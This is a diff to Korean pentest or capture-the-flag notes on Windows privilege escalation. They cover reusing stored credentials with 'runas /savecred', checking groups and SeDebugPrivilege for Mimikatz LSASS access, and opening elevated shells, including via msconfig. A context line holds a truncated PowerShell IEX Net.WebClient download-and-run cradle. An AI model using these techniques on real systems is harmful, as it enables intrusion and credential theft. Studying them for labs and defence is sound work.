@@ -49,48 +49,54 @@ runas /savecred /user:Administrator "powershell -c IEX(New-Object Net.WebClient)
 :: 도메인 계정으로 실행
 runas /savecred /user:<도메인>\Administrator "cmd.exe"  # ← 수정
 ```
-### runas로 연 CMD에서 권한 확인 및 새 창 실행
+## runas로 연 CMD에서 계정과 권한 확인
 
-저장된 자격증명으로 다른 계정의 CMD를 연 뒤, 새 창에서 계정과 권한을 확인한다.
+저장된 자격증명으로 다른 계정의 CMD를 연다.
 
 ```cmd
 runas /savecred /user:<컴퓨터이름>\<사용자이름> cmd
 ```
 
+새 CMD에서 다음을 확인한다.
+
 ```cmd
 whoami
+cmdkey /list
 whoami /groups
 whoami /priv | findstr /i SeDebugPrivilege
 ```
 
-`runas /savecred`는 실행 계정을 바꾸지만 관리자 권한을 자동으로 적용하지 않는다. `BUILTIN\Administrators`가 `Group used for deny only`로 표시되면 현재 CMD는 UAC로 제한된 상태다.
+- `whoami`: 새 CMD가 **어느 계정**으로 실행 중인지 확인한다.
+- `cmdkey /list`: **그 계정에 저장된 자격증명**을 확인한다. `Target`은 사용 대상, `User`는 저장된 계정이다. 비밀번호는 표시하지 않는다.
+- `whoami /groups`: `BUILTIN\Administrators`를 찾는다. `Group used for deny only`이면 **이 CMD에서는 관리자 그룹 권한이 제한된 상태**다. 관리자 CMD라면 `High Mandatory Level`도 확인할 수 있다.
+- `whoami /priv | findstr /i SeDebugPrivilege`: LSASS 접근에 필요한 권한이 현재 CMD에 있는지 확인한다. `Disabled`로 표시되어도 권한 자체는 있으며, Mimikatz의 `privilege::debug`로 활성화할 수 있다.
 
-현재 CMD와 **같은 권한의 일반 PowerShell**을 새 창으로 연다.
+**새 CMD 또는 PowerShell 열기**
+
+아래 명령은 모두 현재 CMD에서 실행한다.
 
 ```cmd
+REM 현재 CMD와 같은 권한의 새 PowerShell
 start powershell.exe
-```
 
-**관리자 CMD**를 요청한다. UAC 확인 창이 나타날 수 있다.
-
-```cmd
+REM UAC 확인을 거쳐 관리자 CMD 요청
 powershell.exe -NoProfile -Command "Start-Process cmd.exe -Verb RunAs"
-```
 
-**관리자 PowerShell**을 요청한다. UAC 확인 창이 나타날 수 있다.
-
-```cmd
+REM UAC 확인을 거쳐 관리자 PowerShell 요청
 powershell.exe -NoProfile -Command "Start-Process powershell.exe -Verb RunAs"
 ```
 
-관리자 그룹 계정의 CMD가 UAC로 제한된 환경에서는 `msconfig`를 실행한 뒤 **Tools → Command Prompt → Launch**로 새 CMD를 열 수 있다.
+`start powershell.exe`는 권한을 올리지 않는다. `-Verb RunAs`를 사용한 두 명령은 UAC 확인 창을 띄우며, 승인 또는 관리자 자격증명이 필요할 수 있다.
+
+**msconfig에서 관리자 CMD 열기**
+
+관리자 그룹에 속하지만 현재 CMD가 UAC로 제한된 경우 `msconfig`를 실행한다.
 
 ```cmd
 msconfig
 ```
 
-새 CMD에서 `whoami /groups`와 `whoami /priv`로 실제 권한을 다시 확인한다. `msconfig` 방법의 성공 여부는 계정의 관리자 그룹 소속과 Windows의 UAC 설정에 따라 달라진다.
-
+열린 창에서 **Tools → Command Prompt → Launch**를 눌러 새 CMD를 연다. 새 CMD에서 `whoami /groups`를 다시 실행해 `Administrators` 그룹이 활성화되고 `High Mandatory Level`인지 확인한다. `Launch` 횟수로 권한이 올라가는 것이 아니라, 새 CMD를 실행한 `msconfig`의 권한을 이어받는 것이다.
 ## root.txt / flag 직접 읽기
 
 ```bash
